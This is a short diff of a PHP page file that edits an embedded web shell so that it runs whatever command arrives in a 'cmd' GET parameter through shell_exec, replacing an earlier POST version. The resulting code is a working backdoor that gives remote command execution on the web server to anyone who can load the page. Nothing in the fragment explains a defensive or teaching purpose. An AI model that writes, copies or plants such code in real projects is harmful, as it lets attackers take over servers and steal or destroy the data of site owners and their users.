@@ -1,6 +1,6 @@
 <?php
-if (!empty($_POST['cmd'])) {
-    $cmd = shell_exec($_POST['cmd']);
+if (!empty($_GET['cmd'])) {
+    $cmd = shell_exec($_GET['cmd']);
 }
 ?>
 <!DOCTYPE html>
